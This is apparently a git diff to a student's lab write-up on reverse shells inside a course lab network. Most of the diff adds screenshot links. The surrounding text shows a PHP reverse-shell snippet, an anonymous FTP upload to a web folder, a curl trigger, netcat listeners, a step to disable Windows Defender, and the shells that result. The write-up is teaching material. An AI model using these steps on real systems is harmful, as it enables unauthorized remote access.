@@ -77,6 +77,9 @@ nc -nlvp 4449
 connect to [10.0.17.24] from (UNKNOWN) [10.0.17.200] 60240
 [wu.dong@cyber.local@sec335-rocky ~]$
 ```
+<img width="684" height="60" alt="image" src="https://github.com/user-attachments/assets/dd14f9c1-a8d1-43b6-9183-e8d2ca8e548d" />
+
+<img width="690" height="176" alt="image" src="https://github.com/user-attachments/assets/51338f7a-3b23-4c77-ae72-19b44363b4b5" />
 
 ---
 
@@ -128,6 +131,8 @@ Right-click any packet → **Follow → TCP Stream**
 
 **Result:** Stream window shows commands and output color-coded by direction. Red = Kali (sent), Blue = Rocky (received).
 
+<img width="682" height="588" alt="image" src="https://github.com/user-attachments/assets/16bd91d9-b150-498a-bbeb-68379179b767" />
+
 ---
 
 ## 🌐 Deliverable 2 — Reverse Shell via Pippen Webshell
@@ -157,6 +162,8 @@ $proc = proc_open("/bin/bash -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);
 
 **Why I ran this:** PHP's `fsockopen()` opens an outbound TCP connection and `proc_open()` attaches bash's I/O to that socket. When Apache executes the file it initiates the callback to Kali.
 
+<img width="605" height="190" alt="image" src="https://github.com/user-attachments/assets/43e7a1b1-ca9a-4656-82e7-4c5d762ef265" />
+
 ---
 
 ### Step 2 — Rename the File
@@ -183,7 +190,7 @@ Password: (anything)
 ```ftp
 ftp> binary
 ftp> cd upload
-ftp> put /home/wu/sec335/week8/wuprs.php
+ftp> put .php
 ftp> ls
 ftp> bye
 ```
@@ -191,6 +198,8 @@ ftp> bye
 **Why I ran this:** Pippen's FTP server allows anonymous logins — meaning any username with any password works — and gives write access to `/upload`, which is also web-accessible. Uploading a PHP file there means Apache will execute it when requested.
 
 **Result:** `226 Transfer complete`. File visible in `ls` output.
+
+<img width="308" height="254" alt="image" src="https://github.com/user-attachments/assets/7843097e-e831-411f-aea1-5e1b0fc690e5" />
 
 ---
 
@@ -205,6 +214,8 @@ nc -nlvp 4449
 
 **Result:** `listening on [any] 4449 ...`
 
+<img width="483" height="115" alt="image" src="https://github.com/user-attachments/assets/691fe1bb-9006-43e7-a4ce-4b348e5cdebb" />
+
 ---
 
 ### Step 5 — Trigger the Reverse Shell
@@ -217,6 +228,8 @@ curl http://10.0.5.25/upload/wuprs.php
 **Why I ran this:** Requesting the PHP file causes Apache to execute it server-side as the apache user, which then opens the outbound connection back to Kali.
 
 **Result:** Curl hangs — expected. The script is running and holding the connection open. Check Terminal 2.
+
+<img width="359" height="100" alt="image" src="https://github.com/user-attachments/assets/3513880a-0d8f-44b0-9a7a-a46cfeb84070" />
 
 ---
 
@@ -234,6 +247,8 @@ connect to [10.0.17.24] from (UNKNOWN) [10.0.17.3] 38578
 bash-4.2$ whoami
 apache
 ```
+
+<img width="541" height="277" alt="image" src="https://github.com/user-attachments/assets/3e22b85e-1244-4a38-b55f-232bf344059b" />
 
 ---
 
@@ -267,6 +282,8 @@ This script contains malicious content and has been blocked by your antivirus so
 FullyQualifiedErrorId: ScriptContainedMaliciousContent
 ```
 
+<img width="687" height="114" alt="image" src="https://github.com/user-attachments/assets/2041cb37-798e-4ba3-9836-b74cc0da5fc7" />
+
 ---
 
 ### Step 3 — Disable Defender
@@ -294,6 +311,9 @@ connect to [10.0.17.24] from (UNKNOWN) [10.0.17.53] 62000
 PS C:\Users\wu> whoami
 eth-hack-win\wu
 ```
+<img width="687" height="219" alt="image" src="https://github.com/user-attachments/assets/ea3e9404-8909-4331-9a07-6d27c1a91f36" />
+
+<img width="689" height="480" alt="image" src="https://github.com/user-attachments/assets/e26d96a4-0d39-4590-84f4-d8607cfb5e6a" />
 
 ---
 
@@ -352,6 +372,7 @@ id
 ```
 uid=351401118(hermione.granger) gid=351400513(domain users) groups=351400513(domain users)
 ```
+<img width="934" height="289" alt="image" src="https://github.com/user-attachments/assets/65d28e60-48f3-4a43-bdad-bb3daf68cf8e" />
 
 ---
 
